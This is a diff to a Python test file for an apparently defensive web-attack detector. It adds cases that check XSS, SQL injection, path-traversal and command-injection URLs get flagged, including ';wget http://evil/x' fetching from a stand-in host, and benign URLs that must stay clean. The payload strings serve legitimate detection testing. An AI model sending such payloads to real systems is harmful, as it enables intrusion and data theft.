@@ -7,7 +7,7 @@ while a real break-out into SQL still fires — even when URL-encoded.
 """
 import unittest
 
-from mirage.detector import _injection_signals
+from mirage.detector import _injection_signals, _payload_classes, classify
 from mirage.fingerprint import Request
 
 
@@ -30,6 +30,46 @@ class PayloadMarkerTest(unittest.TestCase):
     def test_traversal_and_xss_still_match(self):
         for payload in ("/..%2f..%2fetc/passwd", "/p?x=<script>alert(1)</script>"):
             self.assertTrue(carries_payload(payload), payload)
+
+
+class HardenedCoverageTest(unittest.TestCase):
+    def test_xss_beyond_script_tag(self):
+        for payload in ("/s?q=<img src=x onerror=alert(1)>", "/s?q=<svg onload=alert(1)>",
+                        "/go?u=javascript:alert(1)", "/s?q=<iframe src=//evil>"):
+            self.assertTrue(carries_payload(payload), payload)
+
+    def test_command_injection(self):
+        for payload in ("/r?c=;wget http://evil/x", "/r?x=$(whoami)", "/r?x=`id`",
+                        "/r?c=1||ping evil"):
+            self.assertTrue(carries_payload(payload), payload)
+
+    def test_more_sql_injection(self):
+        for payload in ("/p?id=1;waitfor delay '0:0:5'", "/p?id=1 AND sleep(5)",
+                        "/p?id=1 UNION ALL SELECT 1,2", "/p?q=' or 1=1 from information_schema"):
+            self.assertTrue(carries_payload(payload), payload)
+
+    def test_double_encoding_is_decoded(self):
+        self.assertTrue(carries_payload("/i?id=1'%2520union%2520select%2520pw"))
+
+    def test_windows_traversal(self):
+        self.assertTrue(carries_payload("/f?p=..%2f..%2fwindows%2fwin.ini"))
+
+    def test_innocent_urls_stay_clean(self):
+        for benign in ("/blog/c++-tips", "/calc?x=3&y=2", "/filter?price=10&sort=asc",
+                       "/p?x=1;id=2", "/api/orders?page=2", "/cart?add=42"):
+            self.assertFalse(carries_payload(benign), benign)
+
+    def test_evidence_names_the_classes(self):
+        signal = next(s for s in _injection_signals([Request("/s?q=<script>", 200, 0.0)])
+                      if s.name == "injection_payloads")
+        self.assertIn("XSS", signal.evidence)
+
+    def test_an_xss_only_session_is_flagged_as_injection(self):
+        requests = [Request(f"/s?q=<img src=x onerror=alert({i})>", 200, float(i) * 0.5)
+                    for i in range(8)]
+        verdict = classify(requests)
+        self.assertTrue(verdict.is_attacker)
+        self.assertEqual(verdict.mode, "injection")
 
 
 if __name__ == "__main__":
